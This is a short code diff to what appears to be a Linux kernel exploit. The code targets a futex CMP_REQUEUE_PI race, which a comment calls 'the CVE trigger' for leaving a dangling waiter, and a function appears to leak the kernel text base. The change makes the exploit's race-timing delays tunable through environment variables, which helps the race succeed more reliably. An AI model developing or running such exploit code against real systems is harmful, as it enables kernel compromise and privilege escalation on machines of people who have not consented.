@@ -444,7 +444,14 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
   SYSCHK(clock_gettime(CLOCK_MONOTONIC, &timeout));
   timeout.tv_sec += SLIDE_WAIT_SECONDS;
 #ifdef SLIDE_WAIT_NSEC
-  timeout.tv_nsec += SLIDE_WAIT_NSEC;
+  {
+    static long wake_ns = -1;
+    if (wake_ns < 0) {
+      const char *v = getenv("SLIDE_WAKE_NSEC");
+      wake_ns = (v && *v) ? atol(v) : (long)SLIDE_WAIT_NSEC;
+    }
+    timeout.tv_nsec += wake_ns;
+  }
   if (timeout.tv_nsec >= 1000000000L) {
     timeout.tv_sec += 1;
     timeout.tv_nsec -= 1000000000L;
@@ -581,7 +588,16 @@ uint64_t slide_child_leak_stext(void) {
    * cycle must be fully formed so the requeue takes the EDEADLK
    * rollback = the CVE trigger. Early fire = ret=0 clean requeue,
    * no dangling waiter, nothing to exploit. */
-  usleep(2000);
+  {
+    static int settle_us = -1;
+    if (settle_us < 0) {
+      const char *v = getenv("SLIDE_SETTLE_USEC");
+      settle_us = (v && *v) ? atoi(v) : 2000;
+    }
+    if (settle_us > 0) {
+      usleep(settle_us);
+    }
+  }
 
   errno = 0;
   pr_info("slide main firing CMP_REQUEUE_PI\n");
